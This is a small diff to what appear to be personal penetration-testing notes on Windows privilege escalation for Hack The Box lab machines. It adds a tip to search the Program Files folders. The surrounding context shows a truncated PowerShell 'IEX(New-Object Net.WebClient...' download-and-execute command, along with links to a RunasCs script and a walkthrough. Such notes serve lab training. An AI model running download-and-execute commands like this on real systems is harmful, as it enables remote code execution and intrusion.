@@ -29,6 +29,10 @@ Start-Process -FilePath "powershell" -argumentlist "IEX(New-Object Net.webClient
 ```
 Alternative option: use this PS script. https://github.com/A1vinSmith/RunasCs/blob/master/Invoke-RunasCs.ps1
 
+# Look into Program Files for interesting
+* Program Files
+* Program Files (x86) <- less chance tho
+
 # icacls on interestings
 ### `icacls job.bat`
 https://app.hackthebox.com/machines/Markup/walkthroughs
